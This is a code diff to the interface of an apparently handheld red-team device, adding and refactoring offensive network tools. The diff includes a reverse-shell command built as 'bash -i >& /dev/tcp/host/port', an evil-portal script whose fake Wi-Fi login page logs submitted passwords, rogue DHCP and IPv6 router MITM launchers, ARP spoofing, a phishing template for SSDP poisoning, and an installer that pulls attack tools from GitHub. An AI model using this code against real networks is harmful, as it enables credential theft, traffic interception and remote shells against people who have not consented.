@@ -18,6 +18,8 @@
 
 #include "tool_screens.h"
 
+#include "redteam_install.h"
+
 #include "favorites_actions.h"
 #include "launch_catalog.h"
 #include "cap_screens.h"
@@ -49,6 +51,7 @@
 #include "prompt_screen.h"
 #include "result_list_screen.h"
 #include "device_classify.h"
+#include "kvxgotchi_screen.h"
 #include "run_screen.h"
 #include "wardrive_screen.h"
 #include "shell_util.h"
@@ -70,6 +73,7 @@
 #include "usb_probe.h"
 #include "wifi_analyzer_screen.h"
 #include "elevate.h"
+#include "sandbox.h"
 #include "wifi_monitor.h"
 #include "wifi_scan.h"
 
@@ -99,6 +103,7 @@
 #include <filesystem>
 #include <fstream>
 #include <functional>
+#include <initializer_list>
 #include <map>
 #include <memory>
 #include <mutex>
@@ -374,6 +379,10 @@ Screen make_info(VM& vm, AssetManager& assets, const std::string& title, const s
 
 // Password prompt before a raw socket helper. After a successful grant, reopen the same tool.
 Screen ask_net_caps(VM& vm, AssetManager& assets, ToolId id, const std::string& param) {
+    if (const std::string msg = platform::sandbox_root_block_message(); !msg.empty()) {
+        return std::make_unique<screen::DocScreen>(vm, assets, "Administrator", msg,
+                                                   platform::sandbox_root_copy_text());
+    }
     if (!platform::sudo_available()) {
         return make_info(vm, assets, "Administrator",
                          "This tool needs raw network access. sudo is not installed, so the password prompt cannot run.");
@@ -390,6 +399,31 @@ Screen ask_net_caps(VM& vm, AssetManager& assets, ToolId id, const std::string& 
             vm.open_tool(id, param);
         },
         true);
+}
+
+// Root password / net-cap grant, or sandbox warning when elevation cannot work.
+Screen require_root_session(VM& vm, AssetManager& assets, ToolId id, const std::string& param) {
+    if (platform::root_session_ready()) return {};
+    if (const std::string msg = platform::sandbox_root_block_message(); !msg.empty()) {
+        return std::make_unique<screen::DocScreen>(vm, assets, "Administrator", msg,
+                                                   platform::sandbox_root_copy_text());
+    }
+    return ask_net_caps(vm, assets, id, param);
+}
+
+// BLE tools need the adapter powered. Offer a one-tap enable, then reopen the tool.
+Screen require_ble_radio(VM& vm, AssetManager& assets, ToolId id, const std::string& param) {
+    if (platform::ble_power_is_on()) return {};
+    return make_options(vm, assets, "Bluetooth is off",
+                        {{"This tool needs Bluetooth enabled.", {}},
+                         {"Turn Bluetooth on", [&vm, id, param]() {
+                              std::string err;
+                              if (!platform::ble_power_on(err) || !platform::ble_power_is_on()) {
+                                  nav_info(vm, err.empty() ? "Could not enable Bluetooth" : err);
+                                  return;
+                              }
+                              vm.open_tool(id, param);
+                          }}});
 }
 
 Screen make_info_card(VM& vm, AssetManager& assets, const std::string& title,
@@ -903,6 +937,50 @@ Worker root_stream_worker(std::string status_text, std::vector<std::string> argv
         const bool ok = platform::run_root_stream(
             argv, [&cancel]() { return cancel.load(); },
             [&log](const std::string& line) { log(printable(line)); }, err);
+        if (!ok) {
+            log(err.empty() ? "could not start" : err);
+            status("error");
+            return;
+        }
+        status(cancel ? "stopped" : "finished");
+    };
+}
+
+// Hold the USB stick in monitor mode via kvxputerzero-wifimon --hold, then run
+// tcpdump on the capture iface the helper reports (may be kvxmon).
+Worker monitor_tcpdump_worker(std::string status_text, std::string mon_iface,
+                              std::vector<std::string> tcpdump_argv) {
+    return [status_text, mon_iface, tcpdump_argv](Cancel& cancel, const Log& log, const Status& status) {
+        platform::WifiMonitorSession hold;
+        std::string err;
+        if (!hold.start(mon_iface, err, platform::WifiMonitorSession::Mode::Hold)) {
+            log(err.empty() ? "monitor helper failed" : err);
+            status("error");
+            return;
+        }
+        const std::string cap = hold.capture_ifname().empty() ? mon_iface : hold.capture_ifname();
+        status(status_text + "  (" + cap + ")");
+        log("monitor on " + cap);
+
+        // Insert/replace -i <iface> so tcpdump hits the held capture iface.
+        std::vector<std::string> argv = tcpdump_argv;
+        bool have_i = false;
+        for (size_t i = 0; i + 1 < argv.size(); ++i) {
+            if (argv[i] == "-i") {
+                argv[i + 1] = cap;
+                have_i = true;
+                break;
+            }
+        }
+        if (!have_i) {
+            argv.insert(argv.begin() + 1, "-i");
+            argv.insert(argv.begin() + 2, cap);
+        }
+
+        const bool ok = platform::run_root_stream(
+            argv, [&cancel]() { return cancel.load(); },
+            [&log](const std::string& line) { log(printable(line)); }, err);
+        hold.stop();
         if (!ok) {
             log(err.empty() ? "could not start" : err);
             status("error");
@@ -2826,7 +2904,10 @@ screen::WardriveScreen::WorkerFn ble_wall_worker(BleMode mode) {
     };
 }
 
-Screen make_ble_wall(VM& vm, AssetManager& assets, BleMode mode, const char* title, const char* slug) {
+Screen make_ble_wall(VM& vm, AssetManager& assets, ToolId id, const std::string& param, BleMode mode,
+                     const char* title, const char* slug) {
+    if (!platform::net_helpers_ready()) return ask_net_caps(vm, assets, id, param);
+    if (Screen need = require_ble_radio(vm, assets, id, param); need) return need;
     auto s = std::make_unique<screen::WardriveScreen>(vm, assets, title, "Device", ble_wall_worker(mode));
     s->set_save_slug(slug);
     s->set_show_channel(false);  // BLE has no Wi-Fi channel
@@ -5993,8 +6074,9 @@ Screen make_wifi_ap_info(VM& vm, AssetManager& assets) {
                 return;
             }
 
-            if (!link.associated || link.channel < 1 || link.channel > 11 || link.bssid.empty()) {
-                fields.push_back({"clients", "associate first (ch 1-11)"});
+            const uint16_t link_mhz = platform::wifi_channel_to_freq(static_cast<uint8_t>(link.channel));
+            if (!link.associated || link_mhz == 0 || link.bssid.empty()) {
+                fields.push_back({"clients", "associate first (2.4/5 GHz)"});
                 publish(fields, status, kind);
                 while (!cancel) std::this_thread::sleep_for(std::chrono::milliseconds(200));
                 return;
@@ -6019,7 +6101,7 @@ Screen make_wifi_ap_info(VM& vm, AssetManager& assets) {
                 while (!cancel) std::this_thread::sleep_for(std::chrono::milliseconds(200));
                 return;
             }
-            session.set_channel(static_cast<uint8_t>(link.channel));
+            session.set_freq(link_mhz);
 
             std::map<std::string, int> sta_rssi; // MAC → last rssi
             auto publish_clients = [&]() {
@@ -6046,7 +6128,10 @@ Screen make_wifi_ap_info(VM& vm, AssetManager& assets) {
                 size_t hdr = 0;
                 int8_t rssi = -128;
                 uint8_t ch = 0;
-                if (!platform::wifi_parse_radiotap(frame.data(), frame.size(), hdr, rssi, ch)) continue;
+                uint16_t freq = 0;
+                if (!platform::wifi_parse_radiotap(frame.data(), frame.size(), hdr, rssi, ch, freq))
+                    continue;
+                (void)freq;
                 if (hdr >= frame.size()) continue;
                 uint8_t sta[6]{};
                 if (!platform::wifi_sta_from_data_frame(frame.data() + hdr, frame.size() - hdr, bssid,
@@ -6452,11 +6537,21 @@ std::string tool_help(ToolId id) {
                "evil-ssdp.";
     case ToolId::NetSmbEnum:
         return "SMB Enum\n\nEnumerates SMB shares, users and policy on a host.\n\nExample target: "
-               "192.168.1.10\n\nControls: Up/Down scroll, Esc stops.\nNeeds: root + enum4linux or "
+               "192.168.1.10\n\nControls: Up/Down scroll, Esc stops.\nNeeds: root + enum4linux-ng or "
                "smbclient.";
     case ToolId::NetSwitchDns:
         return "Switch DNS\n\nPoints this device's DNS resolver at a server you choose.\n\nExample: "
                "1.1.1.1\n\nControls: Esc back.\nNeeds: root.";
+    case ToolId::NetRogueDhcp:
+        return "Rogue DHCP\n\nRaces the real DHCP server to hand clients a gateway/DNS you choose "
+               "(redirect / MITM). The lease range is taken from this interface's /24.\n\nEnter the "
+               "gateway+DNS IP to advertise (usually your own IP).\n\nControls: Up/Down scroll, Esc "
+               "stops.\nNeeds: root + dnsmasq.";
+    case ToolId::NetIpv6RaMitm:
+        return "IPv6-RA MITM\n\nAdvertises this host as the default IPv6 router (SLAAC) so IPv6 "
+               "traffic routes through you. This is the 'become the router' variant, not a flood.\n\n"
+               "Enter an IPv6 prefix, e.g. 2001:db8:1::/64.\n\nControls: Esc stops.\nNeeds: root + "
+               "fake_router6 (thc-ipv6).";
     case ToolId::NetArpMitm:
         return "Network Hijack\n\nARP-MITM a victim and the gateway (intercept, not cut) with IP "
                "forwarding on.\n\nEnter the victim IP (e.g. 192.168.1.20).\n\nControls: Esc stops and "
@@ -6477,9 +6572,10 @@ std::string tool_help(ToolId id) {
                "hcxdumptool. No deauth.\n\nSaved to /tmp/kvxputerzero-captures.\n\nControls: Esc stops.\n"
                "Needs: root + hcxdumptool + a USB monitor adapter (required).";
     case ToolId::WifiEvilPortal:
-        return "Evil Portal\n\nRogue open AP + captive login page that logs posted credentials.\n\n"
-               "Enter an SSID (letters/digits/space/-_. , max 32). Connect a phone to the AP; the "
-               "login page pops up; creds stream here.\nSaved to /tmp/kvxputerzero-evilportal/creds.log.\n\n"
+        return "Evil Portal\n\nRogue open AP + captive page served to clients; posted form fields are "
+               "logged.\n\nFirst pick the frontend: the built-in page, or your own .html dropped in the "
+               "portals folder (~/kvxputer/portals). Then enter an SSID (letters/digits/"
+               "space/-_. , max 32). Logged to /tmp/kvxputerzero-evilportal/creds.log.\n\n"
                "Controls: Esc tears it all down.\nNeeds: root + hostapd/dnsmasq/python3 + an AP-capable "
                "adapter.";
     case ToolId::WifiPassRecovery:
@@ -6496,9 +6592,69 @@ std::string tool_help(ToolId id) {
     case ToolId::BleIBeacon:
         return "iBeacon\n\nAdvertises an Apple iBeacon frame (sample UUID) from the controller.\n\n"
                "Controls: Esc stops advertising.\nNeeds: root + btmgmt (bluez).";
+    case ToolId::InstallTools:
+        return "Install Tools\n\nInstalls the Linux tools the red-team apps wrap, so you "
+               "don't have to SSH in.\n\n'Check status' lists which are present. 'Install all' "
+               "installs the Debian packages, then fetches responder and enum4linux-ng from GitHub "
+               "(those two are not in Debian apt). Needs internet + the admin password.\n\n"
+               "evil-ssdp is not included.";
     default:
         return "";
     }
+}
+
+// Missing red-team binary: offer that package and Install all. Empty when every bin is present.
+Screen offer_if_missing(VM& vm, AssetManager& assets, const std::string& title,
+                        std::initializer_list<const char*> bins) {
+    std::vector<MenuEntry> e;
+    for (const char* b : bins) {
+        if (!which_bin(b).empty()) continue;
+        const auto* d = kvx::redteam::find_bin(b);
+        if (!d) continue;
+        e.push_back(stage_entry(vm, ToolId::InstallTools, std::string("Install ") + d->label, "install", d->id));
+    }
+    if (e.empty()) return {};
+    e.push_back(stage_entry(vm, ToolId::InstallTools, "Install all", "install"));
+    return make_options(vm, assets, title, std::move(e));
+}
+
+// Install Tools: guided installer for the Linux tools the red-team apps wrap, so the user
+// never has to SSH in. "Check status" lists what's present; "Install all" runs as root.
+Screen make_install_tools(VM& vm, AssetManager& assets, const Stage& st) {
+    const ToolId id = ToolId::InstallTools;
+    if (st.name == "status") {
+        return make_run(vm, assets, "Tool status", [](Cancel&, const Log& log, const Status& status) {
+            int missing = 0;
+            for (const auto& d : kvx::redteam::kDeps) {
+                const bool have = !which_bin(d.bin).empty();
+                if (!have) ++missing;
+                log(std::string(have ? "[ok] " : "[--] ") + d.label);
+            }
+            log("");
+            log("evil-ssdp (SSDP Poisoner): not in apt - install separately.");
+            status(missing == 0 ? "all installed" : sfmt("%d missing - use Install all", missing));
+        });
+    }
+    if (st.name == "install") {
+        if (which_bin("apt-get").empty())
+            return make_info(vm, assets, "Install Tools",
+                             "apt-get was not found. This device is not Debian/apt-based; install the "
+                             "tools with your own package manager.");
+        const std::string which = trim(st.arg);
+        if (!which.empty() && !kvx::redteam::find_id(which))
+            return make_info(vm, assets, "Install Tools", "Unknown tool.");
+        const std::string param = which.empty() ? "install" : ("install:" + which);
+        if (Screen need = require_root_session(vm, assets, id, param); need) return need;
+        const auto* dep = which.empty() ? nullptr : kvx::redteam::find_id(which);
+        const std::string title = dep ? (std::string("Install ") + dep->label) : "Install all";
+        return make_run(vm, assets, title,
+                        root_stream_worker(title, {"/bin/bash", "-c", kvx::redteam::install_cmd(which)}),
+                        tool_help(id));
+    }
+    std::vector<MenuEntry> e;
+    e.push_back(stage_entry(vm, id, "Check status", "status"));
+    e.push_back(stage_entry(vm, id, "Install all", "install"));
+    return make_options(vm, assets, "Red-team tools setup", std::move(e));
 }
 
 // Responder: LLMNR / NBT-NS / mDNS poisoning + NTLMv2 capture. Wraps the installed
@@ -6506,14 +6662,9 @@ std::string tool_help(ToolId id) {
 // mDNS-poison family (they are the same tool's roles).
 Screen make_responder(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::NetResponder;
-    if (!platform::root_session_ready()) return ask_net_caps(vm, assets, id, st.name);
+    if (Screen miss = offer_if_missing(vm, assets, "Responder", {"responder"})) return miss;
+    if (Screen need = require_root_session(vm, assets, id, st.name); need) return need;
     const std::string bin = which_bin("responder");
-    if (bin.empty())
-        return make_info(vm, assets, "Responder",
-                         "Responder is not installed.\n\n"
-                         "Install the 'responder' package to poison LLMNR / NBT-NS / mDNS and "
-                         "capture NTLMv2 hashes. Captured hashes are written to Responder's own "
-                         "logs directory.");
     std::string err;
     const auto ifc = platform::default_route_iface(err);
     if (ifc.name.empty())
@@ -6532,7 +6683,7 @@ Screen make_reverse_shell(VM& vm, AssetManager& assets, const Stage& st) {
         uint16_t port = 0;
         if (!split_host_port(trim(st.arg), host, port, 0) || port == 0 || !valid_host(host))
             return make_info(vm, assets, "Reverse Shell", "Enter a listener as host:port (e.g. 10.0.0.5:4444).");
-        if (!platform::root_session_ready()) return ask_net_caps(vm, assets, id, "run:" + st.arg);
+        if (Screen need = require_root_session(vm, assets, id, "run:" + st.arg); need) return need;
         const std::string tgt = host + ":" + std::to_string(port);
         const std::string cmd = "bash -i >& /dev/tcp/" + host + "/" + std::to_string(port) + " 0>&1";
         return make_run(vm, assets, "Reverse Shell",
@@ -6545,12 +6696,9 @@ Screen make_reverse_shell(VM& vm, AssetManager& assets, const Stage& st) {
 // (wraps tcpdump). Read-only; no transmit.
 Screen make_eap_sniff(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::NetEapSniff;
-    if (!platform::root_session_ready()) return ask_net_caps(vm, assets, id, st.name);
+    if (Screen miss = offer_if_missing(vm, assets, "EAP Sniff", {"tcpdump"})) return miss;
+    if (Screen need = require_root_session(vm, assets, id, st.name); need) return need;
     const std::string bin = which_bin("tcpdump");
-    if (bin.empty())
-        return make_info(vm, assets, "EAP Sniff",
-                         "tcpdump is not installed.\n\nInstall it to passively capture 802.1X "
-                         "EAPOL / EAP-Identity frames on the active interface.");
     std::string err;
     const auto ifc = platform::default_route_iface(err);
     if (ifc.name.empty())
@@ -6565,39 +6713,47 @@ Screen make_eap_sniff(VM& vm, AssetManager& assets, const Stage& st) {
 // to a fake service page (credential capture). Wraps evil-ssdp.
 Screen make_ssdp_poison(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::NetSsdpPoison;
-    if (!platform::root_session_ready()) return ask_net_caps(vm, assets, id, st.name);
+    if (Screen need = require_root_session(vm, assets, id, st.name); need) return need;
     const std::string bin = which_bin("evil-ssdp");
     if (bin.empty())
         return make_info(vm, assets, "SSDP Poisoner",
-                         "evil-ssdp is not installed.\n\nInstall it to answer SSDP/UPnP discovery "
-                         "with a spoofed device and capture credentials through the fake service page.");
+                         "evil-ssdp is not installed.\n\nIt is not in Debian apt, so Install Tools "
+                         "cannot fetch it. Install it from the evil-ssdp project.");
     std::string err;
     const auto ifc = platform::default_route_iface(err);
     if (ifc.name.empty())
         return make_info(vm, assets, "SSDP Poisoner",
                          "No active network interface" + (err.empty() ? std::string() : ": " + err));
+    // evil-ssdp serves its phishing page from a bundled template; without -t newer
+    // versions error out. "microsoft-azure" is one of its shipped sets.
     return make_run(vm, assets, "SSDP Poisoner",
-                    root_stream_worker("evil-ssdp on " + ifc.name, {bin, ifc.name}), tool_help(id));
+                    root_stream_worker("evil-ssdp on " + ifc.name,
+                                       {bin, "-t", "microsoft-azure", ifc.name}),
+                    tool_help(id));
 }
 
 // SMB Enum: shares / users / policy recon on a host (enum4linux if present, else
 // smbclient -L + nmblookup). Read-only enumeration; runs as the current user.
 Screen make_smb_enum(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::NetSmbEnum;
+    if (which_bin("enum4linux-ng").empty() && which_bin("enum4linux").empty() && which_bin("smbclient").empty()) {
+        if (Screen miss = offer_if_missing(vm, assets, "SMB Enum", {"enum4linux-ng", "smbclient"})) return miss;
+    }
     if (st.name == "run") {
         const std::string host = trim(st.arg);
         if (host.empty() || !valid_host(host))
             return make_info(vm, assets, "SMB Enum", "Enter a host IP or name (e.g. 192.168.1.10).");
         // Stream the output so a slow enum4linux fills the log live and Esc cancels,
         // instead of a blank screen for up to a minute. Runs under the elevated session.
-        if (!platform::root_session_ready()) return ask_net_caps(vm, assets, id, "run:" + st.arg);
+        if (Screen need = require_root_session(vm, assets, id, "run:" + st.arg); need) return need;
         const std::string cmd =
-            "if command -v enum4linux >/dev/null 2>&1; then timeout 60 enum4linux -a " + host + "; "
+            "if command -v enum4linux-ng >/dev/null 2>&1; then timeout 60 enum4linux-ng -A " + host + "; "
+            "elif command -v enum4linux >/dev/null 2>&1; then timeout 60 enum4linux -a " + host + "; "
             "elif command -v smbclient >/dev/null 2>&1; then echo '== shares (smbclient -L) =='; "
             "timeout 20 smbclient -L //" + host + " -N; "
             "command -v nmblookup >/dev/null 2>&1 && { echo; echo '== names (nmblookup -A) =='; "
             "timeout 15 nmblookup -A " + host + "; }; "
-            "else echo 'install smbclient or enum4linux'; fi";
+            "else echo 'install smbclient or enum4linux-ng'; fi";
         return make_run(vm, assets, "SMB Enum",
                         root_stream_worker("enumerating " + host, {"/bin/bash", "-c", cmd}), tool_help(id));
     }
@@ -6611,7 +6767,7 @@ Screen make_switch_dns(VM& vm, AssetManager& assets, const Stage& st) {
     if (st.name == "run") {
         const std::string dns = trim(st.arg);
         if (dns.empty() || !valid_host(dns)) return make_info(vm, assets, "Switch DNS", "Enter a DNS server IP.");
-        if (!platform::root_session_ready()) return ask_net_caps(vm, assets, id, "run:" + st.arg);
+        if (Screen need = require_root_session(vm, assets, id, "run:" + st.arg); need) return need;
         const std::string cmd =
             "printf 'nameserver %s\\n' " + dns + " > /etc/resolv.conf && echo 'set resolv.conf:' && cat /etc/resolv.conf";
         return make_run(vm, assets, "Switch DNS", root_stream_worker("setting DNS " + dns, {"/bin/sh", "-c", cmd}), tool_help(id));
@@ -6619,20 +6775,77 @@ Screen make_switch_dns(VM& vm, AssetManager& assets, const Stage& st) {
     return ask_then(vm, assets, id, "Switch DNS", "DNS server IP", "", "run");
 }
 
+// Rogue DHCP: become a DHCP server on the active interface, handing clients a chosen
+// gateway/DNS (redirect/MITM). Lease range derived from the interface's /24. Wraps dnsmasq.
+Screen make_rogue_dhcp(VM& vm, AssetManager& assets, const Stage& st) {
+    const ToolId id = ToolId::NetRogueDhcp;
+    if (Screen miss = offer_if_missing(vm, assets, "Rogue DHCP", {"dnsmasq"})) return miss;
+    if (st.name == "run") {
+        const std::string gw = trim(st.arg);
+        if (gw.empty() || !valid_host(gw))
+            return make_info(vm, assets, "Rogue DHCP",
+                             "Enter the gateway/DNS IP to hand out (usually your own IP, e.g. 192.168.1.5).");
+        if (Screen need = require_root_session(vm, assets, id, "run:" + st.arg); need) return need;
+        std::string err;
+        const auto route = platform::default_route_iface(err);
+        if (route.name.empty())
+            return make_info(vm, assets, "Rogue DHCP",
+                             "No active interface" + (err.empty() ? std::string() : ": " + err));
+        const std::string cmd =
+            "base=$(ip -o -4 addr show " + route.name +
+            " | awk '{print $4}' | head -1 | cut -d/ -f1 | cut -d. -f1-3); "
+            "[ -z \"$base\" ] && { echo 'no IPv4 on " + route.name + "'; exit 1; }; "
+            "exec dnsmasq -d --bind-interfaces -i " + route.name + " -p 0 --dhcp-authoritative "
+            "--log-dhcp --dhcp-range=${base}.100,${base}.200,1h --dhcp-option=3," + gw +
+            " --dhcp-option=6," + gw;
+        return make_run(vm, assets, "Rogue DHCP",
+                        root_stream_worker("rogue DHCP on " + route.name + " -> gw " + gw,
+                                           {"/bin/bash", "-c", cmd}),
+                        tool_help(id));
+    }
+    return ask_then(vm, assets, id, "Rogue DHCP", "gateway/DNS IP to hand out", "", "run");
+}
+
+// IPv6-RA MITM: advertise this host as the default IPv6 router (SLAAC) so IPv6 traffic
+// routes through us. The "become the router" variant (fake_router6), not a flood.
+Screen make_ipv6_ra_mitm(VM& vm, AssetManager& assets, const Stage& st) {
+    const ToolId id = ToolId::NetIpv6RaMitm;
+    if (Screen miss = offer_if_missing(vm, assets, "IPv6-RA MITM", {"fake_router6"})) return miss;
+    auto is_prefix_ch = [](char c) {
+        return (c >= '0' && c <= '9') || (c >= 'a' && c <= 'f') || (c >= 'A' && c <= 'F') || c == ':' ||
+               c == '/';
+    };
+    if (st.name == "run") {
+        const std::string prefix = trim(st.arg);
+        bool ok = !prefix.empty() && prefix.find(':') != std::string::npos;
+        for (char c : prefix)
+            if (!is_prefix_ch(c)) ok = false;
+        if (!ok)
+            return make_info(vm, assets, "IPv6-RA MITM",
+                             "Enter an IPv6 prefix to advertise, e.g. 2001:db8:1::/64.");
+        if (Screen need = require_root_session(vm, assets, id, "run:" + st.arg); need) return need;
+        const std::string bin = which_bin("fake_router6");
+        std::string err;
+        const auto route = platform::default_route_iface(err);
+        if (route.name.empty())
+            return make_info(vm, assets, "IPv6-RA MITM",
+                             "No active interface" + (err.empty() ? std::string() : ": " + err));
+        return make_run(vm, assets, "IPv6-RA MITM",
+                        root_stream_worker("fake_router6 on " + route.name, {bin, route.name, prefix}),
+                        tool_help(id));
+    }
+    return ask_then(vm, assets, id, "IPv6-RA MITM", "IPv6 prefix e.g. 2001:db8:1::/64", "", "run");
+}
+
 // Network Hijacking: ARP MITM a victim <-> gateway with IP forwarding on (intercept,
 // not cut). Wraps arpspoof (dsniff).
 Screen make_arp_mitm(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::NetArpMitm;
+    if (Screen miss = offer_if_missing(vm, assets, "Network Hijack", {"arpspoof"})) return miss;
     if (st.name == "run") {
         const std::string target = trim(st.arg);
         if (target.empty() || !valid_host(target)) return make_info(vm, assets, "Network Hijack", "Enter the victim IP.");
-        if (!platform::root_session_ready()) return ask_net_caps(vm, assets, id, "run:" + st.arg);
-        const std::string bin = which_bin("arpspoof");
-        if (bin.empty())
-            return make_info(vm, assets, "Network Hijack",
-                             "arpspoof (dsniff) is not installed.\n\nInstall it to MITM a host by "
-                             "spoofing the gateway. IP forwarding is enabled so traffic still flows "
-                             "(intercept, not cut).");
+        if (Screen need = require_root_session(vm, assets, id, "run:" + st.arg); need) return need;
         std::string err;
         const auto route = platform::default_route_iface(err);
         if (route.name.empty() || route.gateway.empty())
@@ -6650,6 +6863,7 @@ Screen make_arp_mitm(VM& vm, AssetManager& assets, const Stage& st) {
 // Key-based auth only (BatchMode); runs under the elevated session's ssh config.
 Screen make_reverse_tunnel(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::NetReverseTunnel;
+    if (Screen miss = offer_if_missing(vm, assets, "Reverse Tunnel", {"ssh"})) return miss;
     if (st.name == "run") {
         std::vector<std::string> tok;
         {
@@ -6671,9 +6885,7 @@ Screen make_reverse_tunnel(VM& vm, AssetManager& assets, const Stage& st) {
         for (const auto& p : {rport, lport})
             for (char c : p)
                 if (c < '0' || c > '9') return make_info(vm, assets, "Reverse Tunnel", "Ports must be numeric.");
-        if (which_bin("ssh").empty())
-            return make_info(vm, assets, "Reverse Tunnel", "ssh is not installed.");
-        if (!platform::root_session_ready()) return ask_net_caps(vm, assets, id, "run:" + st.arg);
+        if (Screen need = require_root_session(vm, assets, id, "run:" + st.arg); need) return need;
         const std::string fwd = rport + ":localhost:" + lport;
         return make_run(vm, assets, "Reverse Tunnel",
                         root_stream_worker("ssh -R " + fwd + " -> " + dest,
@@ -6693,7 +6905,7 @@ Screen make_change_mac(VM& vm, AssetManager& assets, const Stage& st) {
     };
     if (st.name == "run") {
         const std::string a = trim(st.arg);
-        if (!platform::root_session_ready()) return ask_net_caps(vm, assets, id, "run:" + st.arg);
+        if (Screen need = require_root_session(vm, assets, id, "run:" + st.arg); need) return need;
         std::string err;
         const auto r = platform::default_route_iface(err);
         if (r.name.empty())
@@ -6719,25 +6931,27 @@ Screen make_change_mac(VM& vm, AssetManager& assets, const Stage& st) {
     return ask_then(vm, assets, id, "Change MAC", "'random' or a MAC", "random", "run");
 }
 
-// pcap Sniffer: live tcpdump on the monitor adapter (802.11) if one is selected,
-// else on the active interface (plain traffic).
+// pcap Sniffer: with a USB monitor adapter, hold monitor mode via wifimon then
+// tcpdump 802.11; otherwise sniff the active iface as plain traffic.
 Screen make_wifi_sniffer(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::WifiSniffer;
-    if (!platform::root_session_ready()) return ask_net_caps(vm, assets, id, st.name);
+    if (Screen miss = offer_if_missing(vm, assets, "Sniffer", {"tcpdump"})) return miss;
+    if (Screen need = require_root_session(vm, assets, id, st.name); need) return need;
     const std::string bin = which_bin("tcpdump");
-    if (bin.empty()) return make_info(vm, assets, "Sniffer", "tcpdump is not installed.");
-    std::string iface, note;
     if (monitor_adapter_selected()) {
-        iface = platform::load_monitor_iface();
-        note = "802.11 on " + iface;
-    } else {
-        std::string err;
-        const auto r = platform::default_route_iface(err);
-        iface = r.name;
-        note = "traffic on " + iface + " (no monitor adapter)";
+        if (!platform::net_helpers_ready()) return ask_net_caps(vm, assets, id, st.name);
+        const std::string mon = platform::load_monitor_iface();
+        return make_run(vm, assets, "Sniffer",
+                        monitor_tcpdump_worker("802.11 sniffer", mon, {bin, "-l", "-e", "-n", "-i", mon}),
+                        tool_help(id));
     }
-    if (iface.empty()) return make_info(vm, assets, "Sniffer", "No interface available.");
-    return make_run(vm, assets, "Sniffer", root_stream_worker(note, {bin, "-l", "-n", "-i", iface}), tool_help(id));
+    std::string err;
+    const auto r = platform::default_route_iface(err);
+    if (r.name.empty()) return make_info(vm, assets, "Sniffer", "No interface available.");
+    return make_run(vm, assets, "Sniffer",
+                    root_stream_worker("traffic on " + r.name + " (no monitor adapter)",
+                                       {bin, "-l", "-n", "-i", r.name}),
+                    tool_help(id));
 }
 
 // Handshake / PMKID capture: hcxdumptool on the monitor adapter -> hashcat 22000.
@@ -6748,12 +6962,8 @@ Screen make_wifi_handshake(VM& vm, AssetManager& assets, const Stage& st) {
         return make_info(vm, assets, "Handshake / PMKID",
                          "Select a USB monitor adapter first (WiFi -> Monitor adapter). 802.11 "
                          "capture needs monitor mode.");
-    if (!platform::root_session_ready()) return ask_net_caps(vm, assets, id, st.name);
-    const std::string bin = which_bin("hcxdumptool");
-    if (bin.empty())
-        return make_info(vm, assets, "Handshake / PMKID",
-                         "hcxdumptool is not installed.\n\nInstall it to capture WPA handshakes and "
-                         "PMKIDs (hashcat mode 22000) on the monitor adapter. No deauth flooding.");
+    if (Screen miss = offer_if_missing(vm, assets, "Handshake / PMKID", {"hcxdumptool"})) return miss;
+    if (Screen need = require_root_session(vm, assets, id, st.name); need) return need;
     const std::string mon = platform::load_monitor_iface();
     const std::string cmd =
         "mkdir -p /tmp/kvxputerzero-captures; exec hcxdumptool -i " + mon +
@@ -6766,8 +6976,9 @@ Screen make_wifi_handshake(VM& vm, AssetManager& assets, const Stage& st) {
 // DNS (dnsmasq) + a captive login page that logs posted credentials (python3). The
 // foreground `tail -f` streams captures to the screen; the trap + process-group kill
 // tears everything down on Esc. iface/ssid are injected as pre-validated bash vars.
-std::string build_evil_portal_script(const std::string& iface, const std::string& ssid) {
-    std::string s = "IFACE=\"" + iface + "\"\nSSID=\"" + ssid + "\"\n";
+std::string build_evil_portal_script(const std::string& iface, const std::string& ssid,
+                                     const std::string& frontend) {
+    std::string s = "IFACE=\"" + iface + "\"\nSSID=\"" + ssid + "\"\nFRONTEND=\"" + frontend + "\"\n";
     s += R"SH(set +e
 DIR=/tmp/kvxputerzero-evilportal
 AP_IP=10.0.0.1
@@ -6796,7 +7007,12 @@ EOF
 cat > "$DIR/portal.py" <<'PYEOF'
 import http.server,urllib.parse,datetime,os
 D=os.path.dirname(os.path.abspath(__file__))
-PAGE=b"<!doctype html><html><head><meta name=viewport content='width=device-width,initial-scale=1'><title>WiFi Login</title></head><body style='font-family:sans-serif;max-width:360px;margin:40px auto'><h2>WiFi Login</h2><form method=POST action=/login><p>Email<br><input name=email style='width:100%'></p><p>Password<br><input name=password type=password style='width:100%'></p><button>Connect</button></form></body></html>"
+DEFAULT=b"<!doctype html><html><head><meta name=viewport content='width=device-width,initial-scale=1'><title>WiFi Login</title></head><body style='font-family:sans-serif;max-width:360px;margin:40px auto'><h2>WiFi Login</h2><form method=POST action=/login><p>Email<br><input name=email style='width:100%'></p><p>Password<br><input name=password type=password style='width:100%'></p><button>Connect</button></form></body></html>"
+_f=os.environ.get('KVX_PORTAL_FRONTEND','')
+try:
+ PAGE=open(_f,'rb').read() if (_f and os.path.isfile(_f)) else DEFAULT
+except Exception:
+ PAGE=DEFAULT
 class H(http.server.BaseHTTPRequestHandler):
  def _p(self,b=PAGE,c=200):
   self.send_response(c);self.send_header('Content-Type','text/html');self.send_header('Content-Length',str(len(b)));self.end_headers();self.wfile.write(b)
@@ -6816,6 +7032,7 @@ HPID=$!
 sleep 2
 if ! kill -0 "$HPID" 2>/dev/null; then echo "hostapd failed (adapter may not support AP mode):"; cat "$DIR/hostapd.log"; exit 1; fi
 dnsmasq -C "$DIR/dnsmasq.conf" -d >"$DIR/dnsmasq.log" 2>&1 &
+export KVX_PORTAL_FRONTEND="$FRONTEND"
 python3 "$DIR/portal.py" &
 echo "Evil Portal up: SSID '$SSID' on $IFACE ($AP_IP)."
 echo "Captures -> $DIR/creds.log. Waiting for credentials (Esc to stop)..."
@@ -6828,8 +7045,24 @@ tail -n +1 -f "$DIR/creds.log"
 // Needs root, hostapd/dnsmasq/python3, and an AP-capable Wi-Fi adapter.
